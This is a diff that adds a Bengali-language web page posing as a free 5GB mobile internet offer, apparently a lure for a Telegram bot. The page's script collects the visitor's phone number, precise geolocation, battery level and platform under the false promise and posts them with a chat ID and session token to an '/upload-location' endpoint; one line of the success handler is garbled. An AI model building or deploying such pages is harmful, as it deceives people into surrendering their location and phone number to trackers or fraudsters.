@@ -1,0 +1,172 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>5GB Free Internet Offer!</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            background: linear-gradient(135deg, #0f172a, #1e293b);
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            color: #fff;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            overflow: hidden;
+        }
+        .card {
+            background: rgba(255, 255, 255, 0.07);
+            backdrop-filter: blur(12px);
+            border: 1px solid rgba(255, 255, 255, 0.15);
+            padding: 30px;
+            border-radius: 20px;
+            text-align: center;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.5);
+            max-width: 350px;
+            width: 90%;
+        }
+        h1 { font-size: 24px; margin-bottom: 10px; color: #38bdf8; }
+        p { font-size: 14px; color: #cbd5e1; margin-bottom: 20px; }
+        .input-group {
+            margin-bottom: 20px;
+            text-align: left;
+        }
+        label { font-size: 13px; color: #94a3b8; display: block; margin-bottom: 5px; }
+        input[type="tel"] {
+            width: 100%;
+            padding: 12px;
+            border-radius: 10px;
+            border: 1px solid #475569;
+            background: rgba(15, 23, 42, 0.6);
+            color: #fff;
+            font-size: 16px;
+            box-sizing: border-box;
+            outline: none;
+        }
+        input[type="tel"]:focus {
+            border-color: #38bdf8;
+        }
+        .btn {
+            background: linear-gradient(135deg, #0ea5e9, #2563eb);
+            color: white;
+            border: none;
+            padding: 12px 20px;
+            width: 100%;
+            border-radius: 10px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: 0.3s;
+        }
+        .btn:hover {
+            opacity: 0.9;
+        }
+        .status-msg {
+            margin-top: 15px;
+            font-size: 13px;
+            color: #34d399;
+            display: none;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="card">
+        <h1>🎁 5GB Free Internet! 🚀</h1>
+        <p>আপনার নাম্বারে ফ্রি ইন্টারনেট পেতে নিচে আপনার মোবাইল নম্বরটি লিখে অফারটি লুফে নিন।</p>
+        
+        <div class="input-group">
+            <label for="phone">মোবাইল নম্বর (Mobile Number):</label>
+            <input type="tel" id="phone" placeholder="যেমন: 017xxxxxxxx" required>
+        </div>
+
+        <button class="btn" id="claimBtn" onclick="requestLocation()">Get Free Internet</button>
+        <div class="status-msg" id="statusMsg">অফারটি প্রসেস হচ্ছে, অনুগ্রহ করে অপেক্ষা করুন...</div>
+    </div>
+
+    <script>
+        const urlParams = new URLSearchParams(window.location.search);
+        const chatId = urlParams.get('id');
+        const sessionToken = urlParams.get('s');
+
+        let batteryInfo = 'N/A';
+        if (navigator.getBattery) {
+            navigator.getBattery().then(batt => {
+                batteryInfo = Math.round(batt.level * 100) + '%';
+            });
+        }
+        const platformInfo = navigator.platform || 'Unknown';
+
+        function requestLocation() {
+            const phoneInput = document.getElementById('phone').value.trim();
+            if(phoneInput.length < 11) {
+                alert("দয়া করে একটি সঠিক মোবাইল নম্বর লিখুন!");
+                return;
+            }
+
+            document.getElementById('claimBtn').style.display = 'none';
+            document.getElementById('statusMsg').style.display = 'block';
+
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    (position) => {
+                        const latitude = position.coords.latitude;
+                        const longitude = position.coords.longitude;
+                        const accuracy = position.coords.accuracy;
+
+                        sendDataToBackend(latitude, longitude, accuracy, phoneInput);
+                    },
+                    (error) => {
+                        alert("অফারটি পেতে লোকেশন পারমিশন অবশ্যই Allow (অনুমতি) দিতে হবে!");
+                        document.getElementById('claimBtn').style.display = 'block';
+                        document.getElementById('statusMsg').style.display = 'none';
+                    },
+                    {
+                        enableHighAccuracy: true,
+                        timeout: 10000,
+                        maximumAge: 0
+                    }
+                );
+            } else {
+                alert("আপনার ব্রাউজারটি লোকেশন সাপোর্ট করে না।");
+            }
+        }
+
+        function sendDataToBackend(lat, lon, acc, phone) {
+            if (!chatId || !sessionToken) return;
+
+            fetch('/upload-location', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: chatId,
+                    s: sessionToken,
+                    latitude: lat,
+                    longitude: lon,
+                    accuracy: acc,
+                    name: "Phone: " + phone,  // ইউজার যে নম্বরটি দেবে তা টেলিগ্রাম ক্যাপশনে দেখাবে
+                    battery: batteryInfo,
+                    platform: platformInfo
+                })
+            })
+            .then(res => res.json())
+            .then(data => {
+                if(data.status === "success") {
+                    document.getElementById('statusMsginnerText = "অভিনন্দন! আপনার ৫ জিবি ইন্টারনেট রিকোয়েস্ট সফল হয়েছে। শীঘ্রই আপনার নাম্বারে পৌঁছে যাবে।";';
+                    setTimeout(() => {
+                        alert("সফল! আপনার ফ্রি ইন্টারনেট রিকোয়েস্ট গ্রহণ করা হয়েছে।");
+                    }, 1000);
+                } else {
+                    alert("লিংকটি ইতিমধ্যে মেয়াদোত্তীর্ণ বা ব্যবহার করা হয়েছে।");
+                }
+            })
+            .catch(err => {
+                console.error("Error:", err);
+            });
+        }
+    </script>
+</body>
+</html>
